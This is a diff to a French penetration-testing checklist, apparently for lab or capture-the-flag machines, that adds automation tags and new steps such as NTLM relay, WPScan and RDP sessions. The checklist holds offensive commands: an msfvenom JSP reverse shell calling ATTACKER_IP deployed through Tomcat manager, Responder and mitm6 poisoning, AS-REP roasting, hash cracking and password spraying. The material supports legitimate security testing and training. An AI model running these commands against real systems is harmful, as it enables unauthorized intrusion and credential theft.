@@ -16,7 +16,7 @@ Une case par test. Quand toutes les cases d'une phase sont cochées, la machine 
 - [ ] Outils à jour :: pdtm -update-all && nuclei -update-templates
 - [ ] Connectivité vérifiée :: ping -c2 $IP ; ip route get $IP
 - [ ] Journal des commandes activé :: script -a ~/box/NOM/session.log (ou tmux avec un grand history-limit)
-- [ ] Responder en fond si réseau Windows interne :: sudo responder -I tun0 -dwv (remplacer tun0 par l'interface du réseau)
+- [ ] Responder en fond si réseau Windows interne :: sudo responder -I tun0 -dwv (remplacer tun0 par l'interface du réseau) {auto: responder}
 
 ## 2. Découverte et ports
 
@@ -67,7 +67,7 @@ Une case par test. Quand toutes les cases d'une phase sont cochées, la machine 
 
 - [ ] Bannière et version :: ssh-audit $IP ; nc -nv $IP 22
 - [ ] Méthodes d'authentification :: nmap -p22 --script ssh-auth-methods --script-args="ssh.user=root" $IP (mot de passe, clé)
-- [ ] Clés privées trouvées ailleurs :: chmod 600 id_rsa ; ssh -i id_rsa user@$IP ; si passphrase : ssh2john id_rsa > h ; john h --wordlist=/usr/share/wordlists/rockyou.txt
+- [ ] Clés privées trouvées ailleurs :: chmod 600 id_rsa ; ssh -i id_rsa user@$IP ; si passphrase : ssh2john id_rsa > h ; john h --wordlist=/usr/share/wordlists/rockyou.txt {auto: crack-file}
 - [ ] Utilisateurs et mots de passe trouvés ailleurs :: nxc ssh $IP -u users.txt -p passwords.txt --no-bruteforce --continue-on-success (apparie la ligne N des deux fichiers)
 
 ### SNMP (161 UDP) {ports: 161}
@@ -104,7 +104,7 @@ Une case par test. Quand toutes les cases d'une phase sont cochées, la machine 
 
 ### Accès distants {ports: 23,3389,5900,5985,5986}
 
-- [ ] RDP :: nxc rdp $IP -u user -p pass ; nmap -p3389 --script rdp-enum-encryption $IP (BlueKeep : voir section 3)
+- [ ] RDP :: nxc rdp $IP -u user -p pass ; nmap -p3389 --script rdp-enum-encryption $IP (BlueKeep : voir section 3) ; session graphique : xfreerdp3 /v:$IP /u:user /p:pass /cert:ignore {auto: nxc-auth,xfreerdp}
 - [ ] WinRM :: nxc winrm $IP -u user -p pass ; evil-winrm -i $IP -u user -p pass {auto: nxc-auth,evil-winrm}
 - [ ] VNC :: nmap -p5900 --script vnc-info $IP ; vncviewer $IP (sans mot de passe ?)
 - [ ] Telnet :: nc -nv $IP 23 puis creds par défaut (admin:admin, root:root, cisco:cisco)
@@ -188,7 +188,7 @@ dessous utilisent $URL.
 
 - [ ] Tomcat :: curl -s -u tomcat:s3cret $URL/manager/text/list ; WAR : msfvenom -p java/jsp_shell_reverse_tcp LHOST=ATTACKER_IP LPORT=4444 -f war > s.war puis curl -u tomcat:s3cret --upload-file s.war "$URL/manager/text/deploy?path=/s"
 - [ ] Jenkins :: curl -s -o /dev/null -w '%{http_code}\n' $URL/script (200 = console Groovy accessible) ; curl -s $URL/asynchPeople/
-- [ ] WordPress :: curl -s $URL/wp-json/wp/v2/users ; curl -s -o /dev/null -w '% {http_code}\n' $URL/xmlrpc.php ; curl -s $URL/wp-config.php.bak
+- [ ] WordPress :: wpscan --url $URL --enumerate vp,vt,u ; curl -s $URL/wp-json/wp/v2/users ; curl -s -o /dev/null -w '% {http_code}\n' $URL/xmlrpc.php ; curl -s $URL/wp-config.php.bak {auto: wpscan}
 - [ ] GitLab / Gitea :: curl -s -o /dev/null -w '%{http_code}\n' $URL/users/sign_up ; version : curl -s $URL/help | grep -i version ; projets publics : $URL/explore
 - [ ] Grafana, Kibana, Prometheus, Portainer, phpMyAdmin :: nuclei -u $URL -tags grafana,kibana,prometheus,portainer,phpmyadmin -silent ; creds admin:admin
 - [ ] Spring Boot :: curl -s $URL/actuator/env ; curl -s $URL/actuator/heapdump -o heap.hprof puis strings heap.hprof | grep -i password
@@ -203,7 +203,9 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Session nulle SMB / LDAP :: nxc smb $DC -u '' -p '' --shares --users --pass-pol ; ldapsearch -x -H ldap://$DC -s base namingcontexts puis ldapsearch -x -H ldap:// $DC -b "DN" "(objectClass=user)" sAMAccountName
 - [ ] Utilisateurs Kerberos :: kerbrute userenum -d $DOMAIN --dc $DC $WL/Usernames/xato-net-10-million-usernames.txt {auto: kerbrute-users}
 - [ ] AS-REP roasting :: impacket-GetNPUsers $DOMAIN/ -usersfile users.txt -no-pass -dc-ip $DC -format hashcat -outputfile asrep.txt puis hashcat -m 18200 asrep.txt rockyou.txt {auto: asrep-roast}
-- [ ] Responder et mitm6 :: sudo responder -I eth0 -dwv ; sudo mitm6 -d $DOMAIN ; hashs : hashcat -m 5600 netntlmv2.txt rockyou.txt
+- [ ] Responder et mitm6 :: sudo responder -I eth0 -dwv ; sudo mitm6 -d $DOMAIN ; hashs : hashcat -m 5600 netntlmv2.txt rockyou.txt {auto: responder}
+- [ ] Relai NTLM (pas de signature SMB) :: impacket-ntlmrelayx -t $DC -smb2support {auto: ntlmrelayx}
+- [ ] Horloge avec le DC (KRB_AP_ERR_SKEW) :: ntpdate -q $DC, ou faketime si > 5 min d'écart {auto: clock-check}
 - [ ] Signature SMB / LDAP :: nxc smb 10.10.10.0/24 --gen-relay-list relay.txt ; nxc ldap $DC -u user -p pass -M ldap-checker
 - [ ] Politique de verrouillage lue avant tout spray :: nxc smb $DC -u '' -p '' --pass-pol ou rpcclient -U "" -N $DC -c getdompwinfo (noter le seuil et la fenêtre)
 - [ ] Spray d'un mot de passe courant :: nxc smb $DC -u users.txt -p 'Welcome2026!' --continue-on-success (un seul mot de passe par tour, pause entre les tours) {auto: nxc-spray}
